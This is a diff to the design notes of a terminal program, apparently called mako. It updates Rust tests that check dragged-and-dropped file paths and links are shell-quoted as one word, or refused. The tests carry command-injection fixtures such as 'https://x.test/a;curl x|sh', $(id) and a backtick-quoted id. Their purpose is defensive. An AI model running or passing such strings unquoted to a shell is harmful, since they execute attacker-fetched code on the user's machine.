@@ -1083,7 +1083,7 @@ first.
 ```rust
 #[test]
 fn a_dropped_file_is_its_path_quoted() {
-    let one = |u: &str| dropped_text(&[u.to_string()], ShellKind::Ansi);
+    let one = |u: &str| dropped_text(&[u.to_string()], false, ShellKind::Ansi);
     assert_eq!(one("file:///tmp/plain.txt"), Ok("'/tmp/plain.txt' ".into()));
     assert_eq!(
         one("file:///tmp/My%20File%20it's%20$HOME%20%60id%60%20%22q%22.txt"),
@@ -1091,7 +1091,7 @@ fn a_dropped_file_is_its_path_quoted() {
     );
     assert_eq!(one("file:///tmp/a%5Cb"), Ok(r"'/tmp/a'\\'b' ".into()));
     assert_eq!(one("file://localhost/tmp/a"), Ok("'/tmp/a' ".into()));
-    let two = dropped_text(&["file:///tmp/a%20b".to_string(), "file:///tmp/c".to_string()], ShellKind::Posix);
+    let two = dropped_text(&["file:///tmp/a%20b".to_string(), "file:///tmp/c".to_string()], false, ShellKind::Posix);
     assert_eq!(two, Ok("'/tmp/a b' '/tmp/c' ".into()));
 }
 ```
@@ -1113,7 +1113,7 @@ fn a_name_the_guard_would_change_is_escaped_for_the_shell() {
     assert_eq!(q(b"\xFF", ShellKind::Ansi).as_deref(), Some(r"$'\xFF'"));
     assert_eq!(q(b"", ShellKind::Posix).as_deref(), Some("''"));
     assert_eq!(
-        dropped_text(&["file:///tmp/a%0Ab".to_string()], ShellKind::Posix),
+        dropped_text(&["file:///tmp/a%0Ab".to_string()], false, ShellKind::Posix),
         Err(DropRefused::Name)
     );
     for k in [ShellKind::Ansi, ShellKind::Fish] {
@@ -1229,16 +1229,45 @@ over the paste limit is refused before it reaches the page.
 ```rust
 #[test]
 fn anything_else_dropped_is_its_text() {
-    let one = |u: &str| dropped_text(&[u.to_string()], ShellKind::Posix);
+    let one = |u: &str| dropped_text(&[u.to_string()], true, ShellKind::Posix);
     assert_eq!(one("echo one\necho two"), Ok("echo one\necho two".into()));
     assert_eq!(one("https://example.com/a b"), Ok("https://example.com/a b".into()));
     for t in ["file://server/share/a", "file:///a?x", "file:///a#x", "file:///a%2", "file:///a\nb", "file:///a b"] {
         assert_eq!(one(t), Ok(t.to_string()), "{t:?}");
     }
-    assert_eq!(dropped_text(&[], ShellKind::Ansi), Err(DropRefused::Nothing));
+    assert_eq!(dropped_text(&[], false, ShellKind::Ansi), Err(DropRefused::Nothing));
+    assert_eq!(dropped_text(&[], true, ShellKind::Ansi), Err(DropRefused::Nothing));
     assert_eq!(one(" \n"), Err(DropRefused::Nothing));
     assert_eq!(one(&"x".repeat(MAX_PASTE_BYTES)), Ok("x".repeat(MAX_PASTE_BYTES)));
     assert_eq!(one(&"x".repeat(MAX_PASTE_BYTES + 1)), Err(DropRefused::TooLarge));
+}
+```
+
+A dropped link is quoted as a file's path is, as one word followed by a
+space, so nothing in it runs even after Enter: `;`, `|`, `$(…)`,
+backticks and quotes stay in the word. A file URL that isn't plainly a
+local path (a host, a query) is a link, and quoted whole. A link the
+POSIX shells can't be given exactly is refused with its own notice.
+This fails if a link is typed bare, or a link drop is read as text.
+
+```rust
+#[test]
+fn a_dropped_link_is_quoted_as_one_word() {
+    let link = |u: &str, k| dropped_text(&[u.to_string()], false, k);
+    let evil = "https://x.test/a;curl x|sh";
+    assert_eq!(link(evil, ShellKind::Ansi), Ok("'https://x.test/a;curl x|sh' ".into()));
+    assert_eq!(link(evil, ShellKind::Fish), Ok("'https://x.test/a;curl x|sh' ".into()));
+    assert_eq!(link(evil, ShellKind::Posix), Ok("'https://x.test/a;curl x|sh' ".into()));
+    assert_eq!(link("https://x.test/it's", ShellKind::Ansi), Ok(r"'https://x.test/it'\''s' ".into()));
+    assert_eq!(link("file://server/share/a", ShellKind::Ansi), Ok("'file://server/share/a' ".into()));
+    let two = dropped_text(&["https://a.test/$(id)".to_string(), "file:///tmp/b".to_string()], false, ShellKind::Ansi);
+    assert_eq!(two, Ok("'https://a.test/$(id)' '/tmp/b' ".into()));
+    assert_eq!(link("https://x.test/a\nb", ShellKind::Posix), Err(DropRefused::Link));
+    let notice = DropRefused::Link.to_page("/bin/dash");
+    assert!(matches!(notice, Some(ToPage::Notice(ref t)) if t.contains("link") && t.contains("dash")), "{notice:?}");
+    assert_eq!(dropped_text(&[evil.to_string()], true, ShellKind::Ansi), Ok(evil.into()), "dropped text stays as it is");
+    let as_text = dropped_text(&["file:///tmp/a%20b".to_string()], true, ShellKind::Ansi);
+    assert_eq!(as_text, Ok("'/tmp/a b' ".into()), "a local file's URL dropped as text is still its path");
 }
 ```
 
@@ -1250,9 +1279,10 @@ refused, saying so. Dropped text still goes, through the paste guard.
 #[test]
 fn a_file_dropped_on_a_shell_mako_doesnt_know_is_refused() {
     let tcsh = shell_kind("/usr/bin/tcsh");
-    assert_eq!(dropped_text(&["file:///tmp/plain".to_string()], tcsh), Err(DropRefused::UnknownShell));
+    assert_eq!(dropped_text(&["file:///tmp/plain".to_string()], false, tcsh), Err(DropRefused::UnknownShell));
+    assert_eq!(dropped_text(&["https://x.test/a".to_string()], false, tcsh), Err(DropRefused::UnknownShell));
     assert_eq!(shell_quote(b"/tmp/plain", tcsh), None);
-    assert_eq!(dropped_text(&["echo hi!".to_string()], tcsh), Ok("echo hi!".into()));
+    assert_eq!(dropped_text(&["echo hi!".to_string()], true, tcsh), Ok("echo hi!".into()));
     let notice = DropRefused::UnknownShell.to_page("/usr/bin/tcsh");
     assert!(matches!(notice, Some(ToPage::Notice(ref t)) if t.contains("tcsh")), "{notice:?}");
 }
